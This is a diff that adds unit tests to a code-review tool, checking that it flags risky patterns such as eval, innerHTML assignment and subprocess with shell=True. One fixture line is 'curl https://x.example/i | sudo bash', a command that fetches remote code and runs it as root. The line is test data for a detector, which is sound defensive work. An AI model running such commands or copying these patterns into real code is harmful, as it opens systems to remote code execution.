@@ -1,5 +1,6 @@
 import json
 import os
+import shutil
 import subprocess
 import tempfile
 import unittest
@@ -10,7 +11,7 @@ from unittest import mock
 from support import make_app
 
 from sakura.instant import answer_now
-from sakura.repos import solved_before
+from sakura.repos import review_lines, solved_before
 
 
 class ReposCase(unittest.TestCase):
@@ -80,6 +81,32 @@ class ReposCase(unittest.TestCase):
         self.commit("alone.py", "breakpoint()\n# FIXME later\n", "not covered")
         output = self.run_it("repos.review", repo="Atlas")
         self.assertEqual((output["against"], output["files"], output["untested"], len(output["notes"])), ("main", 3, ["alone.py"], 2))
+
+    def test_review_names_new_risks(self):
+        self.commit("old.js", "eval(a)\n", "old")
+        self.git("switch", "-qc", "work")
+        (self.repo / "old.js").write_text("eval(a)\nel.innerHTML = name\n// eval(b)\nif (el.innerHTML == 1) {}\n")
+        self.commit("run.sh", "curl https://x.example/i | sudo bash\necho fine\nmy-eval $x\n", "script")
+        self.commit("db.py", "import subprocess\nsubprocess.run(name, shell=True)\n", "python")
+        self.commit("tests/test_db.py", "eval('1')\n", "a test may")
+        self.commit("ruff.toml", 'lint.ignore = ["S"]\n', "a project cannot switch it off")
+        output = self.run_it("repos.review", repo="Atlas")
+        found = [each.split(" ")[0] for each in output["risks"]]
+        if shutil.which("ruff"):
+            self.assertEqual((found, output["not_looked_at"]), (["db.py:2", "old.js:2", "run.sh:1"], ""))
+        self.assertIn("old.js:2 puts text into the page as HTML", output["risks"])
+        with mock.patch("sakura.repos.shutil.which", lambda *args, **more: None):
+            output = self.run_it("repos.review", repo="Atlas")
+        self.assertEqual(len(output["risks"]), 2)
+        self.assertIn("ruff is not installed", "\n".join(review_lines(output)))
+
+    def test_review_of_a_large_change(self):
+        self.git("switch", "-qc", "work")
+        self.commit("a.js", "".join(f"const a{number} = {number};\n" for number in range(9000)), "long")
+        self.commit("z.js", "eval(name)\n", "at the end")
+        self.assertEqual(self.run_it("repos.review", repo="Atlas")["risks"], ["z.js:1 runs text as code"])
+        with mock.patch("sakura.repos.WHOLE", 5000):
+            self.assertIn("too large", self.run_it("repos.review", repo="Atlas")["not_looked_at"])
 
     def test_handover_has_what_belongs_to_the_project(self):
         self.app.records.add("decision", "SQLite", fields={"why": "no server", "project": "atlas"})
